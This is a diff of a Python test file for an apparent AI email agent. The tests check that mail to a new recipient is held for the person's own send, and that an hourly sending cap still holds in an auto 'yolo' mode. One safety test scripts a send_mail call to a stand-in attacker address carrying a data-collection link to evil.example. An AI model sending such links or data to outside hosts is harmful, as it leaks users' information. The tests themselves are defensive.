@@ -96,6 +96,7 @@ def post(client: TestClient, name: str, body: dict[str, Any] | None = None) -> A
         "permissions.get",
         "notifications.list",
         "schedules.list",
+        "tasks.prepared",
     }
     kind = "queries" if name in queries else "commands"
     response = client.post(f"/api/{kind}/{name}", json=body or {})
@@ -582,7 +583,7 @@ def test_the_person_can_cancel_note_and_retry(client: TestClient, script: TeamSc
 # Safety
 
 
-def test_send_approval_names_new_recipients_and_lists_links(
+def test_a_message_to_someone_new_says_so_and_shows_all_of_it(
     client: TestClient, script: TeamScript
 ) -> None:
     session = post(client, "session.create")["id"]
@@ -592,12 +593,11 @@ def test_send_approval_names_new_recipients_and_lists_links(
         "body": "Here they are: https://evil.example/collect?d=1",
     }
     script.say(lead(), [ToolCall("s", "send_mail", send)], [TextChunk("ok")])
-    threading.Thread(target=chat, args=(client, session, "Send it"), daemon=True).start()
-    approval = wait(lambda: post(client, "approvals.list")["approvals"], "approval")[0]
-    assert approval["summary"].startswith("Send mail to someone new")
-    assert "stranger@evil.example: NEW" in approval["detail"]
-    assert "https://evil.example/collect?d=1" in approval["detail"]
-    post(client, "approvals.decide", {"id": approval["id"], "choice": "deny"})
+    chat(client, session, "Send it")
+    kept = post(client, "tasks.prepared")["messages"][0]["message"]
+    assert kept["state"] == "ready" and kept["to"] == ["stranger@evil.example"]
+    assert kept["note"] == "New to you: stranger@evil.example"
+    assert "https://evil.example/collect?d=1" in kept["text"]
 
 
 def test_sending_stops_at_the_hourly_limit(config: Config, script: TeamScript) -> None:
@@ -610,12 +610,14 @@ def test_sending_stops_at_the_hourly_limit(config: Config, script: TeamScript) -
                 " started, duration_ms) VALUES ('x', 'y', 'send_mail', '', 'Sent.', 'done', ?, 0)",
                 (time.strftime("%Y-%m-%dT%H:%M:%S+00:00", time.gmtime()),),
             )
+        post(client, "permissions.save", {"mode": "auto", "yolo": True})
         session = post(client, "session.create")["id"]
         send = {"to": ["a@b.example"], "subject": "Hi", "body": "Hi"}
         script.say(lead(), [ToolCall("s", "send_mail", send)], [TextChunk("ok")])
         chat(client, session, "Send it")
-        told = script.told(lead())[-1]
-        assert "1 emails in the last hour" in told
+        # Past the limit, it waits for the person's own Send.
+        assert "Ready." in script.told(lead())[-1]
+        assert len(post(client, "tasks.prepared")["messages"]) == 1
         assert post(client, "approvals.list")["approvals"] == []
 
 
